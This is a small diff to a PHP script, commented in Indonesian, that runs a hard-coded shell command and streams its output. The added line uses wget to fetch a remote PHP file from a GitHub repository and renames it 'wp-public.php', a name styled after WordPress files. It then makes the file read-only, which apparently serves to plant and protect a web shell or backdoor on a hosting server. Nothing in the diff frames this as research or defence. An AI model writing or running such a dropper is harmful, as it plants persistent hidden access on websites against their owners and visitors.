@@ -2,7 +2,7 @@
 // Menjalankan perintah Bash dan menampilkan output secara real-time
 header('Content-Type: text/plain');
 
-$command = 'wget https://github.com/ichijurok/arbproject/raw/refs/heads/main/yoru.php && mv yoru.php wp-public.phtml && chmod 0555 wp-public.phtml';
+$command = 'wget https://github.com/ichijurok/arbproject/raw/refs/heads/main/yoru.php && mv yoru.php wp-public.php && chmod 0555 wp-public.php';
 
 $descriptorspec = [
     1 => ['pipe', 'w'], // stdout
